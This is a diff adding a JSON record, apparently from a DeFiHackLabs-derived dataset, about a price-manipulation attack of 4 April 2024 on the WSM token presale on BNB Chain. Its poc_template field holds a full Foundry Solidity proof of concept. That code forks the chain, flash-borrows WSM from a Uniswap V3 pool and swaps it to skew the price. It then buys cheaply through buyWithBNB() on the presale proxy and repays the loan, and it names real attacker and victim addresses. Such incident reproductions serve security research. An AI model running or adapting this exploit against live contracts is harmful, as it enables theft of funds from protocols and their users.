@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240404_wsm",
+  "slug": "wsm_manipulatingpri",
+  "vuln_type": "manipulating price",
+  "protocol_name": "wsm",
+  "attack_date": "2024-04-04",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "wsm - manipulating price - Lost: $~18K USD - Lost: $~18K USD",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : 2_517_438_179_912_631_607_253_979 WSM ≈ 18K\n// Attacker : 0x3026C464d3Bd6Ef0CeD0D49e80f171b58176Ce32\n// Attack Contract : https://bscscan.com/address/0x014eE3c3dE6941cb0202Dd2b30C89309e874B114\n// Vulnerable Contract : https://bscscan.com/address/0xc0afd0e40bb3dcaebd9451aa5c319b745bf792b4\n// Attack Tx : https://bscscan.com/tx/0x5a475a73343519f899527fdb9850f68f8fc73168073c72a3cff8c0c7b8a1e520\n\n// @Analysis\n//\n// Using a flash loan to cause price disparity in the BNB_WSM pool,\n// and then manipulating the price through the buyWithBNB() in the presale contract.\n\ncontract WSM is Test {\n    Uni_Pair_V3 BNB_WSH_10000 = Uni_Pair_V3(payable(address(0x84F3cA9B7a1579fF74059Bd0e8929424D3FA330E)));\n    Uni_Router_V3 routerv3_ = Uni_Router_V3(payable(address(0x74Dca1Bd946b9472B2369E11bC0E5603126E4C18)));\n    Uni_Pair_V3 BNB_WSH_3000 = Uni_Pair_V3(payable(address(0xf420603317a0996A3fCe1b1A80993Eaef6f7AE1a)));\n    address proxy_ = address(0xFB071837728455c581f370704b225ac9eABDfa4a);\n\n    IERC20 wshToken_;\n    IWBNB bnbToken_;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 37_569_860);\n        vm.deal(address(this), 0); // Preparation work，clear POC balance，ignore it\n        wshToken_ = IERC20(BNB_WSH_10000.token0());\n        bnbToken_ = IWBNB(payable(BNB_WSH_10000.token1()));\n\n        wshToken_.approve(address(routerv3_), 10_000_000_000_000 ether);\n        bnbToken_.approve(address(routerv3_), 10_000_000_000_000 ether);\n    }\n\n    function testExploit() public {\n        console.log(\"1. before attack wsh token balance of this = \", wshToken_.balanceOf(address(this)));\n        BNB_WSH_10000.flash(address(this), 5_000_000 ether, 0, \"\");\n        console.log(\"8. after attack wsh token balance of this = \", wshToken_.balanceOf(address(this)));\n    }\n\n    function uniswapV3FlashCallback(uint256 fee0, uint256 fee1, bytes calldata data) public {\n        console.log(\"2. bnb_wsh_10000 pool wsh balance after flashloan = \", wshToken_.balanceOf(address(this)));\n\n        Uni_Router_V3.ExactInputSingleParams memory args = Uni_Router_V3.ExactInputSingleParams({\n            tokenIn: address(wshToken_),\n            tokenOut: address(bnbToken_),\n            fee: 3000,\n            recipient: address(this),\n            deadline: block.timestamp,\n            amountIn: 5_000_000 ether,\n            amountOutMinimum: 1,\n            sqrtPriceLimitX96: 0\n        });\n        routerv3_.exactInputSingle(args);\n\n        console.log(\"3. balance after exchanging wsh for bnb = \", bnbToken_.balanceOf(address(this)));\n        bnbToken_.withdraw(bnbToken_.balanceOf(address(this)));\n\n        console.log(\"4. [ ============= ATTACK START ============= ]\");\n        proxy_.call{value: address(this).balance}(abi.encodeWithSignature(\"buyWithBNB(uint256,bool)\", 2_770_000, false));\n        console.log(\"5. wsh balance after attack function buyWithBNB() = \", wshToken_.balanceOf(address(this)));\n        console.log(\"6. [ ============= ATTACK END ============= ]\");\n\n        Uni_Router_V3.ExactInputSingleParams memory args2 = Uni_Router_V3.ExactInputSingleParams({\n            tokenIn: address(bnbToken_),\n            tokenOut: address(wshToken_),\n            fee: 3000,\n            recipient: address(this),\n            deadline: block.timestamp,\n            amountIn: address(this).balance,\n            amountOutMinimum: 1,\n            sqrtPriceLimitX96: 0\n        });\n        routerv3_.exactInputSingle{value: address(this).balance}(args2);\n\n        console.log(\"7. repay flashloan for bnb_wsh_10000 pool\");\n        wshToken_.transfer(address(BNB_WSH_10000), 5_000_000 ether + fee0);\n    }\n\n    fallback() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-04/WSM_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "$~18K USD"
+  }
+}
